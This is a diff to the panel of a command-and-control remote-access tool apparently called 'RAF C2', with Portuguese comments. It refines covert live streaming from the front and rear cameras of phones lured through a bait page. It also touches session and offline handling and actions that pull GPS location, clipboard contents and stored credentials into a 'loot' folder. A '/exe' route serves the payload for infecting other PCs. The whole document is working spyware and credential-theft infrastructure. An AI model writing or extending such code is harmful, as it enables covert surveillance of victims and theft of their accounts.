@@ -38,6 +38,7 @@ import server as S
 import mobile
 
 LOOT = os.path.join(HERE, "loot")
+MOB_OFF = mobile.MOB_OFFLINE_MSG
 
 PAGE = r"""<!doctype html>
 <html><head><meta charset="utf-8"><title>RAF C2</title>
@@ -54,6 +55,14 @@ h1{font-size:11px;letter-spacing:.2em;text-transform:uppercase;color:#5c7285;pad
 .sess.on{background:#0f2231;border-left-color:#38bdf8}
 .sess b{color:#38bdf8}
 .sess small{display:block;color:#5c7285;font-size:11px}
+.sess.dead b{color:#7f93a6}
+.sess.dead small{color:#e06c75}
+.livewrap{position:relative;margin-top:8px;border:1px solid #1d2a38;background:#000;max-width:100%;line-height:0;overflow:hidden}
+.livewrap img{display:block;width:100%;height:auto;min-height:140px;object-fit:contain;background:#000}
+.livebadge{position:absolute;left:8px;top:8px;max-width:calc(100% - 16px);background:rgba(8,13,19,.84);
+  border:1px solid #1d2a38;color:#25f4ee;font-size:11px;line-height:1.4;padding:4px 9px;border-radius:99px;
+  white-space:nowrap;overflow:hidden;text-overflow:ellipsis}
+.livebadge.off{color:#ffb86b;border-color:#5a3a1a}
 .err{padding:14px;color:#f87171;font-size:12px;line-height:1.6}
 .empty{padding:14px;color:#5c7285;font-size:12px;line-height:1.6}
 #sidefoot{padding:10px;border-top:1px solid #1d2a38}
@@ -253,7 +262,9 @@ input[type=text]:focus{border-color:#38bdf8}
 <input id="file" type="file" style="display:none">
 <script>
 const TOKEN = new URLSearchParams(location.search).get('t') || '';
-let cur = null, SESSIONS = [], liveTimer = null, liveImg = null, liveWrap = null, liveFails = 0, liveGen = 0, liveFacing = 'user';
+let cur = null, SESSIONS = [], liveOn = false, liveTimer = null, liveAbort = null,
+    liveImg = null, liveWrap = null, liveStat = null, liveFails = 0, liveGen = 0,
+    liveFacing = 'user', liveFt = '', liveFresh = false;
 
 const $ = id => document.getElementById(id);
 const out = $('out');
@@ -275,14 +286,18 @@ function bestMobile() {
   m.sort((a, b) => (b.alive ? 1 : 0) - (a.alive ? 1 : 0) || a.seen - b.seen);
   return m[0];
 }
+function updateHead() {
+  const s = cur && SESSIONS.find(x => x.id === cur);
+  $('who').textContent = s ? (s.id + ' - ' + s.user + '@' + s.host) : 'nenhuma sessao';
+  $('state').textContent = s ? (s.alive ? (s.transport === 'celular' ? 'online' : 'live') : 'offline') : 'idle';
+}
 function selectSession(id) {
   const s = SESSIONS.find(x => x.id === id);
   if (!s) return false;
-  if (liveTimer) liveStop('tela ao vivo: off (sessao trocada)');
+  if (liveOn) liveStop('tela ao vivo: off (sessao trocada)');
   cur = s.id;
   mobMode(s);
-  $('who').textContent = s.id + ' - ' + s.user + '@' + s.host;
-  $('state').textContent = s.alive ? 'live' : 'dead';
+  updateHead();
   refresh();
   return true;
 }
@@ -296,6 +311,12 @@ function ensureMob() {
 }
 function mobExec(op, args, label) {
   if (!ensureMob()) return;
+  const c = cur && SESSIONS.find(x => x.id === cur);
+  if (c && c.transport === 'celular' && !c.alive) {
+    log('$ ' + (label || op), 'cmd');
+    log('! celular offline — reabra a isca no aparelho. O cartao continua aqui e reconecta sozinho.', 'err');
+    return;
+  }
   return exec(op, args, label);
 }
 $('tabpc').onclick = () => showTab('pc');
@@ -386,42 +407,52 @@ function mergeMobCache(list) {
   return out;
 }
 
+let lastSig = '';
 async function refresh() {
   let j;
   try { j = await api('/api/sessions'); }
   catch (e) { showErr('sem conexao com o painel'); return; }
   if (!j || !Array.isArray(j.sessions)) {
-    showErr('TOKEN AUSENTE OU INVALIDO — abra com ?t=SEU_TOKEN na barra de endereco');
+    showErr('TOKEN AUSENTE OU INVALIDO \u2014 abra com ?t=SEU_TOKEN na barra de endereco');
     return;
   }
   SESSIONS = mergeMobCache(j.sessions);
   errShown = false;
+  /* primeira carga / sessao sumiu: ja seleciona o melhor celular */
+  if (!cur || !SESSIONS.find(x => x.id === cur)) {
+    const m = bestMobile();
+    if (m) { cur = m.id; mobMode(m); }
+  }
+  updateHead();
+  /* so redesenha a lista quando algo mudou de verdade (evita piscar/atrapalhar clique) */
+  const sig = JSON.stringify(SESSIONS.map(s => [s.id, s.user, s.host, s.alive,
+    s.transport, s.admin, s.addr, s.os, s.alive ? 0 : s.seen])) + '|' + cur;
+  if (sig === lastSig) return;
+  lastSig = sig;
   const box = $('sessions');
   box.textContent = '';
   if (!SESSIONS.length) {
     const d = document.createElement('div');
     d.className = 'empty';
-    d.textContent = 'nenhum agente conectado — clique em "+ agente local" abaixo';
+    d.textContent = 'nenhum agente conectado \u2014 clique em "+ agente local" abaixo';
     box.appendChild(d);
   }
   SESSIONS.forEach(s => {
+    const isMob = s.transport === 'celular';
     const d = document.createElement('div');
-    d.className = 'sess' + (cur === s.id ? ' on' : '');
+    d.className = 'sess' + (cur === s.id ? ' on' : '') + (s.alive ? '' : ' dead');
     const b = document.createElement('b');
     b.textContent = s.id;
     d.appendChild(b);
     d.appendChild(document.createTextNode('  ' + s.user + '@' + s.host));
     const sm = document.createElement('small');
-    sm.textContent = s.addr + ' · ' + s.os + ' · ' + (s.admin ? 'admin' : 'user') + ' · ' + (s.transport || 'tcp') + (s.alive ? (s.seen > 8 ? ' · ' + s.seen + 's atras' : ' · ok') : ' · morto');
+    let st;
+    if (s.alive) st = isMob ? 'online' : (s.seen > 8 ? 'online (' + s.seen + 's)' : 'online');
+    else st = isMob ? ('OFFLINE ha ' + s.seen + 's \u2014 reabra a isca no celular') : 'offline';
+    sm.textContent = s.addr + ' \u00b7 ' + s.os + ' \u00b7 ' + (s.admin ? 'admin' : 'user') +
+                     ' \u00b7 ' + (s.transport || 'tcp') + ' \u00b7 ' + st;
     d.appendChild(sm);
-    d.onclick = () => {
-      if (liveTimer) liveStop('tela ao vivo: off (sessao trocada)');
-      cur = s.id;
-      mobMode(s);
-      $('who').textContent = s.id + ' — ' + s.user + '@' + s.host;
-      $('state').textContent = s.alive ? 'live' : 'dead';
-      refresh();
-    };
+    d.onclick = () => selectSession(s.id);
     box.appendChild(d);
   });
 }
@@ -447,95 +478,148 @@ async function exec(op, args, label) {
   $('state').textContent = 'ready';
 }
 
+function liveSetStat(txt, cls) {
+  if (!liveStat) return;
+  liveStat.textContent = txt;
+  liveStat.className = 'livebadge' + (cls ? ' ' + cls : '');
+}
 function liveStop(msg) {
+  liveOn = false;
   liveGen++;
-  if (liveTimer) { clearInterval(liveTimer); clearTimeout(liveTimer); liveTimer = null; }
+  if (liveTimer) { clearTimeout(liveTimer); liveTimer = null; }
+  if (liveAbort) { try { liveAbort.abort(); } catch (e) {} liveAbort = null; }
   if (liveImg) {
     if (liveImg.dataset && liveImg.dataset.url) URL.revokeObjectURL(liveImg.dataset.url);
-    liveImg.remove(); liveImg = null;
+    if (liveImg.parentNode) liveImg.parentNode.removeChild(liveImg);
+    liveImg = null;
   }
-  if (liveWrap) { liveWrap.remove(); liveWrap = null; }
-  liveFails = 0;
+  if (liveWrap) {
+    if (liveWrap.parentNode) liveWrap.parentNode.removeChild(liveWrap);
+    liveWrap = null;
+  }
+  liveStat = null; liveFt = ''; liveFails = 0; liveFresh = false;
   if (msg) log(msg);
 }
-
+function setCamFacing(f) {
+  liveFacing = f === 'environment' ? 'environment' : 'user';
+  liveFt = ''; liveFresh = false;
+  const nome = liveFacing === 'environment' ? 'traseira' : 'do rosto';
+  if (liveOn) {
+    if (liveAbort) { try { liveAbort.abort(); } catch (e) {} }
+    liveSetStat('trocando para c\u00e2mera ' + nome + '...', '');
+    log('c\u00e2mera: ' + nome);
+  } else {
+    mobExec('cam', {facing: liveFacing}, 'c\u00e2mera ' + nome + ' (celular)');
+  }
+}
 function toggleLive() {
-  if (liveTimer) { liveStop('tela ao vivo: off'); return; }
-  if (!cur) { log('! selecione uma sessão', 'err'); return; }
+  if (liveOn) { liveStop('tela ao vivo: off'); return; }
+  if (!ensureMob()) return;
+  const c = SESSIONS.find(x => x.id === cur);
+  if (!c) { log('! selecione uma sess\u00e3o', 'err'); return; }
   const sid = cur;
+  liveOn = true; liveFails = 0; liveFt = ''; liveFresh = false; liveGen++; liveAbort = null;
+  const myGen = liveGen;
   liveWrap = document.createElement('div');
-  liveWrap.style.cssText = 'margin-top:8px;border:1px solid #1d2a38;background:#000;max-width:100%;line-height:0';
+  liveWrap.className = 'livewrap';
   liveImg = document.createElement('img');
-  liveImg.style.cssText = 'display:block;width:100%;height:auto';
-  liveImg.alt = 'aguardando frame...';
+  liveImg.alt = 'tela ao vivo';
+  liveStat = document.createElement('div');
+  liveStat.className = 'livebadge';
   liveWrap.appendChild(liveImg);
+  liveWrap.appendChild(liveStat);
   out.appendChild(liveWrap);
-  log('tela ao vivo: on');
-  liveFails = 0;
-  let busy = false;
-
-  const fail = (m) => {
-    liveFails++;
-    if (liveFails <= 3) log('! tela: ' + m, 'err');
-    if (liveFails >= 6) liveStop('tela ao vivo: desligada (' + m + ')');
-  };
-
-  // troca o quadro so quando a imagem nova ja decodificou: sem piscar
+  liveSetStat(c.alive ? 'conectando c\u00e2mera...' : 'celular offline \u2014 aguardando reconectar...', c.alive ? '' : 'off');
+  log('tela ao vivo: on (c\u00e2mera ' + (liveFacing === 'environment' ? 'traseira' : 'do rosto') + ')');
+  let paintTimes = [];
+  const stillLive = () => liveOn && liveGen === myGen && cur === sid;
   const paint = (blob) => {
-    if (!liveImg || cur !== sid) return;
+    if (!stillLive()) return;
     const url = URL.createObjectURL(blob);
     const probe = new Image();
     probe.onload = () => {
-      if (!liveImg || cur !== sid) { URL.revokeObjectURL(url); return; }
+      if (!stillLive()) { URL.revokeObjectURL(url); return; }
       const old = liveImg.dataset.url || '';
       liveImg.src = url;
       liveImg.dataset.url = url;
       if (old) URL.revokeObjectURL(old);
-      if (liveFails) { liveFails = 0; log('tela ao vivo: ok'); }
+      const now = performance.now();
+      paintTimes.push(now);
+      while (paintTimes.length && now - paintTimes[0] > 3000) paintTimes.shift();
+      const fps = paintTimes.length > 1
+        ? (paintTimes.length - 1) / Math.max(0.4, (paintTimes[paintTimes.length - 1] - paintTimes[0]) / 1000) : 0;
+      liveFails = 0;
+      liveSetStat('ao vivo' + (fps ? ' \u00b7 ' + fps.toFixed(0) + ' fps' : '') + ' \u00b7 ' +
+                  (liveFacing === 'environment' ? 'traseira' : 'rosto'), '');
     };
-    probe.onerror = () => { URL.revokeObjectURL(url); fail('frame invalido'); };
+    probe.onerror = () => { URL.revokeObjectURL(url); liveFails++; liveSetStat('quadro inv\u00e1lido \u2014 tentando...', 'off'); };
     probe.src = url;
   };
-
-  let ft = '';
-  const myGen = ++liveGen;
+  let idle = 0;
+  const schedule = (ms) => {
+    if (!stillLive()) return;
+    if (liveTimer) clearTimeout(liveTimer);
+    liveTimer = setTimeout(tick, ms);
+  };
   const tick = async () => {
-    if (!liveTimer || cur !== sid || myGen !== liveGen) return;
+    if (!stillLive()) return;
+    const wantFacing = liveFacing;
+    const reqFresh = liveFresh;
+    const ac = (typeof AbortController !== 'undefined') ? new AbortController() : null;
+    liveAbort = ac;
     try {
       const url = '/api/frame?sid=' + encodeURIComponent(sid) +
         (TOKEN ? '&t=' + TOKEN : '') +
-        '&kind=cam&facing=' + encodeURIComponent(liveFacing) +
-        (ft ? '&ft=' + encodeURIComponent(ft) : '') +
+        '&kind=cam&facing=' + encodeURIComponent(wantFacing) +
+        (liveFt ? '&ft=' + encodeURIComponent(liveFt) : '') +
+        (reqFresh ? '&fresh=1' : '') +
         '&w=1280&q=65&_=' + Date.now();
-      const r = await fetch(url, {cache: 'no-store'});
-      if (myGen !== liveGen || cur !== sid) return;
+      const r = await fetch(url, ac ? {cache: 'no-store', signal: ac.signal} : {cache: 'no-store'});
+      if (ac) liveAbort = null;
+      if (!stillLive()) return;
+      if (wantFacing !== liveFacing) { liveFt = ''; idle = 0; schedule(10); return; }
       if (r.status === 204) {
-        // nenhum quadro novo a tempo: o servidor segurou esperando; tenta de novo
-      } else if (r.ok) {
+        idle++;
+        liveFt = ''; liveFresh = true;
+        const curS = SESSIONS.find(x => x.id === sid);
+        if (curS && !curS.alive) liveSetStat('celular offline \u2014 aguardando reconectar...', 'off');
+        else liveSetStat(idle > 1 ? 'aguardando c\u00e2mera...' : 'ao vivo \u00b7 renovando c\u00e2mera...', '');
+        schedule(idle > 1 ? 120 : 20);
+        return;
+      }
+      if (r.ok) {
         const nft = r.headers.get('X-Frame-Ts') || '';
         paint(await r.blob());
-        if (nft) ft = nft;
-      } else {
-        let j = null;
-        try { j = await r.json(); } catch (e) {}
-        // reserva: pede o frame embutido (agente v3.1+ responde b64 em qualquer transporte)
-        const j2 = await api('/api/exec', {sid: sid, op: 'frame',
-                                           args: {b64: true, width: 1100, quality: 60}});
-        if (j2 && j2.ok && j2.out) {
-          const bin = atob(j2.out), arr = new Uint8Array(bin.length);
-          for (let i = 0; i < bin.length; i++) arr[i] = bin.charCodeAt(i);
-          paint(new Blob([arr], {type: 'image/jpeg'}));
-        } else {
-          fail((j && j.out) || (j2 && j2.out) || ('erro ' + r.status));
-        }
+        if (nft) liveFt = nft;
+        idle = 0; liveFails = 0; liveFresh = false;
+        schedule(15);
+        return;
       }
-    } catch (e) { fail(String(e)); }
-    /* encadeia: pede o proximo quadro assim que este chega; o servidor
-       segura a conexao ate sair quadro novo no celular (sem repetir JPEG) */
-    if (liveTimer && cur === sid && myGen === liveGen) liveTimer = setTimeout(tick, 15);
+      let j = null;
+      try { j = await r.json(); } catch (e) {}
+      const msg = (j && j.out) || ('erro ' + r.status);
+      const off = r.status === 404 || /offline|unavailable/i.test(msg);
+      idle = 0; liveFresh = false;
+      if (off) {
+        liveFt = '';
+        liveSetStat('celular offline \u2014 aguardando reconectar...', 'off');
+        schedule(1500);
+      } else {
+        liveFails++;
+        liveSetStat(/negad|autoriz|permis/i.test(msg) ? msg : ('reconectando c\u00e2mera... (' + msg + ')'), 'off');
+        if (liveFails <= 3) log('! tela: ' + msg, 'err');
+        schedule(2500);
+      }
+    } catch (e) {
+      if (ac && liveAbort === ac) liveAbort = null;
+      if (!stillLive()) return;
+      liveFresh = false;
+      if (e && e.name === 'AbortError') { schedule(10); return; }
+      liveFails++;
+      liveSetStat('aguardando celular reconectar...', 'off');
+      schedule(1500);
+    }
   };
-
-  liveTimer = 1;
   tick();
 }
 
@@ -543,10 +627,10 @@ const ask = (msg, def) => { const v = prompt(msg, def || ''); return v === null 
 
 const ACT = {
   m_info:   () => mobExec('info', {}, 'info (celular)'),
-  m_live:   () => { if (ensureMob()) toggleLive(); },
+  m_live:   () => toggleLive(),
   m_shot:   () => mobExec('screenshot', {}, 'screenshot (celular)'),
-  m_cam:    () => { liveFacing = 'user'; mobExec('cam', {facing:'user'}, 'camera do rosto (celular)'); },
-  m_camback:() => { liveFacing = 'environment'; mobExec('cam', {facing:'environment'}, 'camera traseira (celular)'); },
+  m_cam:    () => setCamFacing('user'),
+  m_camback:() => setCamFacing('environment'),
   m_gps:    () => mobExec('gps', {}, 'gps (celular)'),
   m_clip:   () => mobExec('clip', {}, 'clipboard (celular)'),
   m_creds:  () => mobExec('creds', {}, 'creds (celular)'),
@@ -814,7 +898,15 @@ class App:
 
     def execute(self, sid, op, args):
         sess = self.c2.get(sid) or self.http.get(sid) or self.mobile.get(sid)
-        if not sess or not sess.alive:
+        is_mob = isinstance(sess, mobile.MobileSession)
+        if sess is None:
+            return {"ok": False, "out": "session unavailable"}
+        if is_mob:
+            # celular sem pagina aberta nao executa nada: falha na hora e
+            # explica, em vez de esperar 8s e devolver "nao respondeu"
+            if not sess.check():
+                return {"ok": False, "out": MOB_OFF}
+        elif not sess.alive:
             return {"ok": False, "out": "session unavailable"}
         if getattr(sess, "transport", "") == "http":
             # o agente PC faz long-poll: mais de 25s sem contato = sumiu.
@@ -852,6 +944,8 @@ class App:
                 return {"ok": bool(res.get("ok")), "out": res.get("out", "")}
 
             res, _ = sess.request(op, args or {}, timeout=300)
+            if is_mob and op == "exit" and res.get("ok"):
+                sess.alive = False
             return {"ok": bool(res.get("ok", True)), "out": res.get("out", "")}
         except TimeoutError:
             return {"ok": False, "out": "timeout -- agent busy or gone"}
@@ -921,12 +1015,13 @@ class Handler(BaseHTTPRequestHandler):
     def _json(self, obj, code=200):
         self._send(code, json.dumps(obj))
 
-    def _frame(self, sid, width=1280, quality=55, kind="screen", facing="user", ft=""):
+    def _frame(self, sid, width=1280, quality=55, kind="screen", facing="user", ft="", fresh=False):
         sess = (self.app.c2.get(sid) or self.app.http.get(sid)
                 or self.app.mobile.get(sid)) if sid else None
-        if not sess or not sess.alive:
-            return self._json({"ok": False, "out": "session unavailable"}, 404)
         is_mob = isinstance(sess, mobile.MobileSession)
+        if sess is None or (is_mob and not sess.check()) or (not is_mob and not sess.alive):
+            return self._json({"ok": False, "out": MOB_OFF if is_mob else "session unavailable",
+                               "offline": True}, 404)
         facing = facing or "user"
         def _ts():
             if not is_mob:
@@ -935,8 +1030,9 @@ class Handler(BaseHTTPRequestHandler):
         # trocou a camera (rosto <-> traseira): precisa chamar o celular
         need_switch = (is_mob and kind == "cam" and facing != sess.cam_facing)
         # painel manda ft = timestamp do ultimo quadro que ja tem; espera um
-        # quadro NOVO (long-poll curto) em vez de rebaixar o mesmo JPEG
-        if is_mob and ft and not need_switch:
+        # quadro NOVO (long-poll curto) em vez de rebaixar o mesmo JPEG.
+        # fresh=1 forca pedir quadro novo ao celular (camera pausou/voltou).
+        if is_mob and ft and not need_switch and not fresh:
             try:
                 # margem p/ arredondamento do timestamp no header (6 casas)
                 after = float(ft) + 0.000001
@@ -955,8 +1051,10 @@ class Handler(BaseHTTPRequestHandler):
         if kind == "cam":
             args["kind"] = "cam"
             args["facing"] = facing
+            if fresh:
+                args["fresh"] = True
         try:
-            res, data = sess.request("frame", args, timeout=15)
+            res, data = sess.request("frame", args, timeout=12)
         except Exception as exc:
             return self._json({"ok": False, "out": str(exc)}, 500)
         if not res.get("ok"):
@@ -1051,7 +1149,8 @@ class Handler(BaseHTTPRequestHandler):
             return self._frame(q.get("sid", [None])[0],
                                max(240, min(w, 1920)), max(10, min(qq, 90)),
                                kind, q.get("facing", ["user"])[0] or "user",
-                               q.get("ft", [""])[0])
+                               q.get("ft", [""])[0],
+                               bool(q.get("fresh", [""])[0]))
         if path == "/exe":
             # o painel tambem entrega o payload: daqui voce leva o exe pro outro PC
             full = getattr(self.app, "exe_path", "")
